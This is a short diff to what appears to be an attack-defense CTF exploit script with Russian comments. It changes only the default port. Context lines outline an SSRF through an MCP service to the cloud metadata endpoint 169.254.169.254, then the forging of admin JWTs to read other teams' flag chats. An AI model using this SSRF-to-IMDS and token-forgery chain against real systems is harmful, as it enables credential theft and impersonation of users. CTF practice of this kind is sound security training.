@@ -11,7 +11,7 @@
 ответа и подписываем им JWT для любого пользователя (включая админа) — сессия
 принимается сервисом, и мы читаем чужие чаты с флагами.
 
-Использование: ./sploit_4_ssrf_jwt.py <host> [--port 30300] [--imds-url ...]
+Использование: ./sploit_4_ssrf_jwt.py <host> [--port 7777] [--imds-url ...]
 """
 from __future__ import annotations
 
@@ -141,7 +141,7 @@ def forge_jwt(secret: str, user: dict) -> str:
 def main() -> int:
     parser = argparse.ArgumentParser(description="MCP SSRF → IMDS → подделка JWT")
     parser.add_argument("host", help="IP или домен атакуемой команды")
-    parser.add_argument("--port", type=int, default=30300)
+    parser.add_argument("--port", type=int, default=7777)
     parser.add_argument("--imds-url", default="http://169.254.169.254/latest/user-data")
     args = parser.parse_args()
     host, port = args.host, args.port
